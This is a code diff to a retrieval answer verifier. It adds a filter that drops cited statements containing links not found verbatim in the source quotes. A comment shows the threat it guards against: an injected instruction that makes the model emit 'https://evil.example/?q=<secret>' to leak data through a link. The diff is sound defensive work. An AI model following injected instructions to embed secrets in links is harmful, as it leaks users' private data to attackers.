@@ -115,6 +115,31 @@ const MAX_QUOTE_CHARS = 2000;
  * THIS request (`passages` is the per-request alias map, built from an RLS-scoped
  * query) and whose quote is a verbatim (normalised) substring of that passage.
  */
+// Things in a statement that could carry data out or lure a click: URLs, data/script schemes, markdown
+// images/links, and bare domains with ANY top-level domain (attackers aren't limited to .com).
+const LINKISH = /(?:[a-z][a-z0-9+.-]*:\/\/|www\.|\b(?:data|javascript|vbscript|file|mailto):|!\[|\]\()\S*|\b[a-z0-9][a-z0-9-]+(?:\.[a-z0-9-]+)*\.[a-z]{2,24}\b\S*/gi;
+// Not links: file names people cite ("handbook.md") and dotted abbreviations are excluded below.
+const FILE_EXT = /\.(?:pdf|docx?|md|markdown|txt|xlsx?|csv|pptx?|json|png|jpe?g)$/i;
+
+/**
+ * A statement may only contain a URL or link-like text if that exact text is in one
+ * of its verified quotes (i.e. the document really says it). Otherwise an injected
+ * instruction could make the model write "see https://evil.example/?q=<secret>" as
+ * an otherwise well-cited statement. Rendering is plain text anyway (D24); this
+ * keeps the link from being shown at all.
+ */
+export function linksAreQuoted(text: string, citations: { quote: string }[]): boolean {
+  const found = normalize(text)
+    .text.match(LINKISH)
+    ?.filter((m) => !(FILE_EXT.test(m.replace(/[.,;:!?)\]]+$/, "")) && !/[/:?=@]/.test(m)));
+  if (!found || found.length === 0) return true;
+  const quoted = citations.map((c) => normalize(c.quote).text.toLowerCase());
+  return found.every((m) => {
+    const token = m.toLowerCase().replace(/[.,;:!?)\]]+$/, "");
+    return quoted.some((q) => q.includes(token));
+  });
+}
+
 export function verifyAnswer(answer: ModelAnswer, passages: Map<string, RetrievedChunk>): VerificationResult {
   if (answer.status === "not_found") return { status: "not_found", claims: [], dropped: 0, rejectedCitations: 0 };
 
@@ -156,7 +181,7 @@ export function verifyAnswer(answer: ModelAnswer, passages: Map<string, Retrieve
       verified.push({ chunk, quote: chunk.content.slice(start, end), start, end, page: pageForOffset(chunk.pageSpans, start) });
     }
 
-    if (text && verified.length > 0) claims.push({ text, citations: verified });
+    if (text && verified.length > 0 && linksAreQuoted(text, verified)) claims.push({ text, citations: verified });
     else dropped++;
   }
   dropped += Math.max(0, answer.claims.length - MAX_CLAIMS);
